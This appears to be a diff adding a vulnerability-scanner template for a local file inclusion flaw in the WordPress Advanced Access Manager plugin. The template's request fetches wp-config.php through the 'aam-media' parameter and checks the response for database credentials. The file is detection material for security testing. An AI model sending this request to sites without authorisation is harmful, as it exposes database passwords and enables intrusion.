@@ -1,0 +1,30 @@
+id: advanced-access-manager-lfi
+info:
+  name: WordPress Advanced Access Manager < 5.9.9 - Local File Inclusion
+  severity: high
+  tags:
+  - wordpress
+  - wp-plugin
+  - lfi
+  - wp
+  - accessmanager
+  - wpscan
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/?aam-media=wp-config.php'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - DB_NAME
+    - DB_PASSWORD
+  - type: status
+    status:
+    - 200
+fingerprint:
+  technologies:
+  - wordpress
